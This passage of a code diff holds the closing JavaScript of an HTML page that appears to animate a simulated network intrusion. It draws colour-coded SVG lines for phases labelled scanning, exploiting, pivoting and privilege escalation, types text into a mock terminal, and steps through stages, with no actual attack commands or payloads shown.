+            const x1 = fR.left + fR.width / 2 - cR.left;
+            const y1 = fR.top  + fR.height/ 2 - cR.top;
+            const x2 = tR.left + tR.width / 2 - cR.left;
+            const y2 = tR.top  + tR.height/ 2 - cR.top;
+
+            const cpX1 = x1 + (x2-x1)/3, cpY1 = y1;
+            const cpX2 = x1 + 2*(x2-x1)/3, cpY2 = y2;
+            const d = `M ${x1} ${y1} C ${cpX1} ${cpY1}, ${cpX2} ${cpY2}, ${x2} ${y2}`;
+
+            const path = document.createElementNS("http://www.w3.org/2000/svg","path");
+            path.setAttribute("d", d);
+            path.setAttribute("class", `path-line path-active ${styleClass}`);
+
+            const colorMap = { scanning:'#00ff00', exploiting:'#ff0000', pivoting:'#00ffff', privesc:'#ffc800' };
+            path.style.stroke = colorMap[styleClass] || '#00ff00';
+
+            svg.appendChild(path);
+        }
+
+        // ================================================================
+        // TERMINAL TYPING
+        // ================================================================
+        function typeText(text) {
+            const term = document.getElementById('terminal-output');
+            term.innerHTML = '';
+            if (typingTimeout) clearTimeout(typingTimeout);
+            let i = 0;
+            function tick() {
+                if (i < text.length) {
+                    term.innerHTML += text[i] === '\n' ? '<br>' : text[i];
+                    i++;
+                    term.parentElement.scrollTop = term.parentElement.scrollHeight;
+                    typingTimeout = setTimeout(tick, 8);
+                }
+            }
+            tick();
+        }
+
+        // ================================================================
+        // NAVIGATION
+        // ================================================================
+        function nextStep() {
+            if (currentStep < steps.length - 1) { currentStep++; renderStep(); }
+        }
+        function prevStep() {
+            if (currentStep > 0) { currentStep--; renderStep(); }
+        }
+
+        window.addEventListener('resize', () => {
+            document.getElementById('lines-svg').innerHTML = '';
+            const step = steps[currentStep];
+            step.actions.forEach(a => {
+                if (a.type === 'scan' || a.type === 'exploit' || a.type === 'privesc') {
+                    drawLine(a.from, a.to, a.style);
+                }
+            });
+        });
+
+        document.addEventListener('DOMContentLoaded', () => setTimeout(renderStep, 100));
+    </script>
+</body>
+</html>
